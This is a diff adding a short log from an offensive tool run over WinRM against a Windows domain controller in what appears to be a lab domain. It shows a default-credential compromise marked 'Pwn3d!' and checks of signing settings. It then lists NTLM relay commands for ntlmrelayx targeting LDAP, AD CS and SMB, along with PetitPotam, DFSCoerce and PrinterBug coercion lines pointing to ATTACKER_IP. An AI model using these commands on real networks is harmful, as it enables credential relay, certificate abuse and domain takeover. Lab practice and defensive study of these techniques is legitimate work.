@@ -1,0 +1,17 @@
+WINRM                    192.168.56.10   5985   KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 (name:KINGSLANDING) (domain:sevenkingdoms.local) 
+WINRM                    192.168.56.10   5985   KINGSLANDING     [+] sevenkingdoms.local\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.10   5985   KINGSLANDING     [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.10   5985   KINGSLANDING     SMB signing required:    True
+WINRM                    192.168.56.10   5985   KINGSLANDING     LDAPServerIntegrity:     1  (1=None, 2=Require)
+WINRM                    192.168.56.10   5985   KINGSLANDING     SuppressExtendedProtection:
+WINRM                    192.168.56.10   5985   KINGSLANDING     
+WINRM                    192.168.56.10   5985   KINGSLANDING     --- Coerce-vector services ---
+WINRM                    192.168.56.10   5985   KINGSLANDING     
+WINRM                    192.168.56.10   5985   KINGSLANDING     # 1) Start ntlmrelayx with the right target:
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      impacket-ntlmrelayx -t ldap://<DC>      (mint cert / RBCD)
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      impacket-ntlmrelayx -t http://<CA>/certsrv/certfnsh.asp -smb2support
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      impacket-ntlmrelayx -t smb://<RELAY>    (if smb signing disabled there)
+WINRM                    192.168.56.10   5985   KINGSLANDING     # 2) Coerce DC auth back to ATTACKER_IP:
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      petitpotam.py -u U -p P -d D ATTACKER_IP DC_IP
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      dfscoerce.py  ATTACKER_IP DC_IP -u U -p P -d D
+WINRM                    192.168.56.10   5985   KINGSLANDING     #      printerbug.py D/U:P@DC ATTACKER_IP
